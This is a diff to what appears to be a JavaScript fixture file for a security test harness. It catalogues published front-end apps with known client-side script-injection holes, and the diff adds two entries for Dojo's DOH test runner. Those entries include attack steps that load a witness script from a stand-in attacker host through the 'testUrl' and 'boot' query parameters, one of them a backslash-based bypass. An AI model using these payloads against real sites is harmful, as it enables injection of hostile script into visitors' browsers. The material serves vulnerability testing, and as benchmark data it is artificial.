@@ -1,5 +1,5 @@
 /* Published front ends with a hole in them that is known and mended: apps and widgets whose client's own code runs a text of the attacker's, by an
- * advisory that names the way in, each beside a version without it. What the solver says of both is testing/findings/published.mjs's to ask.
+ * advisory that names the way in, each beside a version without it where one is published. What the solver says of both is testing/findings/published.mjs's to ask.
  *
  * Of each: its advisory; `way`, how the attacker's text comes in; `code`, what kind of code it goes through; `versions`, the one with the hole and
  * the first without any known one of its kind, by their archives as in published_apps.mjs; `site`, what a server gives of them, made of what they
@@ -288,6 +288,37 @@ for i in $(seq 60); do sleep 1; curl -sf --noproxy '*' -o index.html http://127.
         '5a8e04114d7f15f77814973ea56b7c38282126fb2930eb82851ffed0b9cd7e04']],
       '0.9.36': [['https://rubygems.org/downloads/yard-0.9.36.gem',
         '5505736c1b00c926f71053a606ab75f02070c5960d0778b901fe9d8b0a470be4']],
+    },
+  },
+  /* The two pages of Dojo's test harness have no clean version: what was mended in the first is walked round in the last that is published. */
+  'dojo-1': {
+    advisory: 'GHSA-536q-8gxx-m782, CVE-2010-2273', way: 'query', code: 'Dojo', replies: true,
+    site: (of, site) => { for (const name of ['dojo', 'util/doh']) cpSync(join(inside(of), name), join(site, name), { recursive: true }); },
+    visit: '/util/doh/runner.html',
+    attack: [
+      { step: 'serve', method: 'GET', url: `${THEIRS}/tests.js`, body: WITNESS },
+      { step: 'open', address: `$/util/doh/runner.html?testUrl=${THEIRS}/tests` },
+    ],
+    versions: {
+      '1.4.1': [['https://download.dojotoolkit.org/release-1.4.1/dojo-release-1.4.1-src.tar.gz',
+        'ba9e080d082c2dc3fb822349bbdfbecb2941df1e9e56a394e824a6463c19905f', ['*/dojo/*', '*/util/doh/*']]],
+    },
+  },
+  'dojo-2': {
+    advisory: 'https://github.com/dojo/util/pull/95', way: 'query', code: 'Dojo', replies: true,
+    site: (of, site) => {
+      cpSync(join(of, 'dojo-1.17.3/package'), join(site, 'dojo'), { recursive: true });
+      cpSync(join(of, 'dojo-util-1.17.3/package/doh'), join(site, 'util/doh'), { recursive: true });
+    },
+    visit: '/util/doh/runner.html',
+    attack: [
+      { step: 'serve', method: 'GET', url: `${THEIRS.replace('https', 'http')}/boot.js`, body: WITNESS },
+      { step: 'open', address: '$/util/doh/runner.html?boot=/\\attacker.test/boot.js' },
+    ],
+    versions: {
+      '1.17.3': [['https://registry.npmjs.org/dojo-util/-/dojo-util-1.17.3.tgz',
+        '1811801438bd81f306834b2c864d6345d649797a32088b3333a7f6732a97e484'], ['https://registry.npmjs.org/dojo/-/dojo-1.17.3.tgz',
+        '84d7e0e59a024885631276f2ae44064b778fbb83d12ecfa0d3fc93f44c9d38b1']],
     },
   },
   'docsify': {
